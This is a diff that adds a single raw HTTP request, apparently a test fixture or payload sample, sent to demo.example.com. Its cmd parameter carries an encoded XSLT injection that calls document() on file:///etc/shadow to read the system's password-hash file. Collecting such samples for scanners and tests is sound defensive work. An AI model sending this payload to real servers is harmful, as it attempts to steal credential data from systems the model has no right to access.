@@ -1,0 +1,4 @@
+GET /a?cmd=\u003Cxsl:variable%20name%3D\u0022x\u0022%20select%3D\u0022document(\u0027file:///etc/shadow\u0027)\u0022/\u003E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
